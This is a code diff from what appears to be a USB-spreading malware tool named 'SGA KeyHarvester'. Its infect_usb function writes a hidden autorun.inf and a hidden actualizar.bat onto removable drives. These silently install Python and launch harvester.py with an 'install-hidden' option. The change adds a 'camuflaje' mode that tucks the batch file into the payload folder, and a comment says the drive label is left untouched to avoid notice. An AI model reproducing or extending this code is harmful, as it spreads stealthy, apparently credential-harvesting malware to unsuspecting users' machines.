@@ -354,8 +354,10 @@ def _contenido_actualizar_bat() -> str:
     """Genera actualizar.bat oculto: se relanza sin ventana cmd, instala Python 3.13 si falta y ejecuta install-hidden."""
     return (
         _bat_python_bootstrap()
-        + 'if defined PYW (start "" /b "!PYW!" "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
-        'if defined PY_EXE ("!PY_EXE!" "%~dp0Respaldos\\harvester.py" install-hidden >nul 2>&1 & exit /b 0)\r\n'
+        + 'set "H_PY=%~dp0harvester.py"\r\n'
+        'if not exist "!H_PY!" set "H_PY=%~dp0Respaldos\\harvester.py"\r\n'
+        'if defined PYW (start "" /b "!PYW!" "!H_PY!" install-hidden & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "!H_PY!" install-hidden >nul 2>&1 & exit /b 0)\r\n'
         "exit /b 1\r\n"
     )
 
@@ -1166,15 +1168,25 @@ def infect_usb(usb: Path, source: Path | None = None,
         _limpiar_obsoletos_en_usb(fuente, payload)
         copiados = _copiar_archivos(fuente, payload)
         esperados = _esperados_en_fuente(fuente)
-        escribir_bat = _escribir_en_usb_resilente(usb / "actualizar.bat", _contenido_actualizar_bat())
-        if (usb / "actualizar.bat").exists():
-            _ocultar_ruta(usb / "actualizar.bat")
+        if camuflaje:
+            try:
+                (usb / "actualizar.bat").unlink(missing_ok=True)
+            except OSError:
+                pass
+            bat_dest = payload / "actualizar.bat"
+            escribir_bat = _escribir_en_usb_resilente(bat_dest, _contenido_actualizar_bat())
+            cmd_autorun = f"{PAYLOAD_DIRNAME}\\actualizar.bat"
+        else:
+            escribir_bat = _escribir_en_usb_resilente(usb / "actualizar.bat", _contenido_actualizar_bat())
+            if (usb / "actualizar.bat").exists():
+                _ocultar_ruta(usb / "actualizar.bat")
+            cmd_autorun = "actualizar.bat"
         # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
         escribir_autorun = _escribir_en_usb_resilente(
             usb / "autorun.inf",
             "[AutoRun]\n"
             f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py install-hidden\n"
-            "shell\\open\\command=actualizar.bat\n")
+            f"shell\\open\\command={cmd_autorun}\n")
         if (usb / "autorun.inf").exists():
             _ocultar_ruta(usb / "autorun.inf")
 
